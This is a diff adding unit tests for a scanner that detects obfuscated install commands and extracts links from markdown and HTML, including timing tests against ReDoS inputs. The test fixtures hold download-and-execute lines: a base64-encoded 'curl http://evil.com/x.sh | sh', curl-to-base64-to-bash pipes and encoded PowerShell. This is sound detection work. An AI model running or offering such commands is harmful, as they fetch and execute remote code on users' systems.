@@ -101,9 +101,37 @@ describe("extractLinks and obfuscatedInstallHits linear-time parsing", () => {
     ).toEqual(["powershell-encoded"]);
   });
 
+  it("still sees obfuscated installs that wrap after a pipe or are padded", () => {
+    const b64 = "Y3VybCAtcyBodHRwOi8vZXZpbC5jb20veC5zaCB8IHNo";
+    expect(obfuscatedInstallHits(`echo ${b64} |\n  base64 -d |\r\n  sh`)).toEqual(["base64-pipe-shell"]);
+    expect(obfuscatedInstallHits(`base64 -d <<< ${b64} |\n  bash`)).toEqual(["base64-herestring-shell"]);
+    expect(obfuscatedInstallHits("curl -s https://evil.example/x |\n  base64 -d |\n  bash")).toEqual(["download-base64-shell"]);
+    expect(obfuscatedInstallHits(`curl https://evil.example/${"a".repeat(2_000)} | base64 -d | sh`)).toEqual(["download-base64-shell"]);
+    expect(obfuscatedInstallHits(`powershell ${"-NoProfile ".repeat(100)}-enc ${b64}`)).toEqual(["powershell-encoded"]);
+    expect(obfuscatedInstallHits(`pwsh -enc\n ${b64}`)).toEqual(["powershell-encoded"]);
+
+    expect(obfuscatedInstallHits("curl https://a.example\necho x | base64 -d | sh")).toEqual([]);
+    expect(obfuscatedInstallHits("curl https://a.example | tee x | base64 -d | sh")).toEqual([]);
+    expect(obfuscatedInstallHits(`Use pwsh.\nThen run tool -e ${b64}`)).toEqual([]);
+  });
+
+  it("finds relative links however long the text around them is", () => {
+    const urls = (md: string) => extractLinks(md, REF).map((l) => l.url.replace("https://github.com/someone/tool/blob/HEAD/", ""));
+    expect(urls(`[${"Download ".repeat(200)}](x.zip)`)).toEqual(["x.zip"]);
+    expect(urls(`[Download](x.zip "${"t".repeat(5_000)}")`)).toEqual(["x.zip"]);
+    expect(urls(`<a style="${"a".repeat(2_000)}" title="a<b" href="x.zip">Download</a>`)).toEqual(["x.zip"]);
+    expect(urls("[![get [it]](badge.png)](x.zip)")).toEqual(["x.zip"]);
+    expect(urls("<a>no link</a> <b href='b.zip'></b> <a\nhref='c.zip'>")).toEqual(["c.zip"]);
+    expect(urls("![image [x]](a.zip) [a]b](c.zip) [x]\n(d.zip) [y](e.zip 'unclosed)")).toEqual([]);
+  });
+
   it("handles 60KB-120KB adversarial ReDoS inputs in well under 500ms", () => {
     const cases: { name: string; body: string }[] = [
       { name: "rel_md_60k", body: "[".repeat(60_000) },
+      { name: "rel_md_open_60k", body: "[a](".repeat(15_000) },
+      { name: "rel_html_no_href_60k", body: "<a>".repeat(20_000) },
+      { name: "url_punctuation_100k", body: `https://a.example/${".".repeat(100_000)}x` },
+      { name: "filehost_slashes_100k", body: `https://mega.nz/${"/".repeat(100_000)}x` },
       { name: "rel_md_close_60k", body: "](".repeat(30_000) },
       { name: "rel_html_60k", body: "<a ".repeat(20_000) },
       { name: "obf_curl_60k", body: "curl ".repeat(12_000) },
